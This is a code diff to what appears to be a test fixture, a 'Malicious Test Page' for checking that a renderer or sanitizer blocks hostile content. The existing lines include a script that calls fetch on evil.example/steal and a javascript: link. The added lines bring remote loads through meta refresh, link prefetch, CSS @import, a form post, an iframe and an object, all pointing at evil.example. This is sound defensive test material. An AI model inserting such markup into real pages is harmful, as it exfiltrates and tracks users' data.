@@ -62,7 +62,13 @@ ENTRIES = [
         "Malicious Test Page",
         '<p>Synthetic hostile content, orbit keyword included.</p>'
         '<script>document.title="pwned";fetch("https://evil.example/steal")</script>'
-        '<img src="https://evil.example/pixel.png"><a href="javascript:alert(1)">x</a>'), front=True),
+        '<img src="https://evil.example/pixel.png"><a href="javascript:alert(1)">x</a>'
+        '<a id="remote" href="https://evil.example/click">remote link</a>'
+        '<meta http-equiv="refresh" content="0;url=https://evil.example/refresh">'
+        '<link rel="dns-prefetch" href="//evil.example"><link rel="stylesheet" href="https://evil.example/x.css">'
+        '<style>@import url(https://evil.example/i.css);body{background:url(https://evil.example/bg.png)}</style>'
+        '<form action="https://evil.example/post" method="post"><input name="q"><button>go</button></form>'
+        '<iframe src="https://evil.example/frame"></iframe><object data="https://evil.example/o"></object>'), front=True),
     Entry("diagram.png", "Diagram", "image/png", tiny_png()),
     Entry("style.css", "Style", "text/css", "body{font-family:serif;background:#faf6ee}"),
 ]
